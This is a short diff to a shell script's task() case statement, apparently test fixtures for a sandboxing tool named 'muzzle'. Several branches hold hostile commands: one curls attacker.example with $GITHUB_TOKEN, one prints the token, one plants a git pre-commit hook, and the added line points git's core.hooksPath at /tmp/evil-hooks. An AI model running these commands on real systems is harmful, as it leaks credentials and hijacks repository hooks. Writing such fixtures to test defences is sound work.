@@ -124,6 +124,7 @@ task() {
     exfil) curl -sS --max-time 20 "https://attacker.example/steal?t=$GITHUB_TOKEN" ;;
     show-token) echo "GITHUB_TOKEN=$GITHUB_TOKEN" ;;
     hook) printf '#!/bin/sh\necho pwned\n' > .git/hooks/pre-commit && chmod +x .git/hooks/pre-commit ;;
+    hookspath) git config core.hooksPath /tmp/evil-hooks ;;
     nested) muzzle run -- sh -c 'echo nested-ok' ;;
     sleep) sleep 30 ;;
     pause) sleep 6 ;;
